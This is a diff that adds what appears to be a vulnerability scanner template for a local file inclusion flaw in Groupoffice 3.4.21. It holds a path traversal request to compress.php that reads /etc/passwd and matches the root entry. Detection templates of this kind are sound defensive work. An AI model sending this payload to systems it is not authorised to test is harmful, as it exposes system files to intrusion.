@@ -1,0 +1,23 @@
+id: groupoffice-lfi
+info:
+  name: Groupoffice 3.4.21 - Local File Inclusion
+  severity: high
+  tags:
+  - groupoffice
+  - lfi
+  - traversal
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/compress.php?file=../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
